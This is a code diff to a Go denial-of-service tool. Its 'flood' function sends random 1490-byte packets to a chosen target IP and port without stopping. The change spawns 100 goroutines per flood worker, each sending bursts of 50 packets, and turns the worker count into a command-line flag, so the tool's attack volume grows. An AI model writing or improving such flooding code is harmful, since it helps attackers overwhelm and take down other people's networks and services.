@@ -1,6 +1,7 @@
 package main
 
 import (
+	"flag"
 	"fmt"
 	"log"
 	"math/rand"
@@ -117,17 +118,23 @@ func flood(targetIP string, port int, packetsSent *int64) {
 
 	payload := generateRandomBytes(1490)
 
-	for {
-		_, err := conn.Write(payload)
-		if err != nil {
-			log.Printf("%sError sending packet: %v%s\n", Red, err, Reset)
-			continue
-		}
-		*packetsSent++
+	for i := 0; i < 100; i++ {
+		go func() {
+			for {
+				for j := 0; j < 50; j++ {
+					conn.Write(payload)
+					*packetsSent++
+				}
+				time.Sleep(100 * time.Millisecond)
+			}
+		}()
 	}
 }
 
 func main() {
+	workers := flag.Int("workers", 10, "Number of workers")
+	flag.Parse()
+
 	rand.Seed(time.Now().UnixNano())
 	showTitle()
 
@@ -147,9 +154,8 @@ func main() {
 	progressBar()
 
 	var packetsSent int64
-	workers := 100
 
-	for i := 0; i < workers; i++ {
+	for i := 0; i < *workers; i++ {
 		go flood(targetIP, port, &packetsSent)
 	}
 
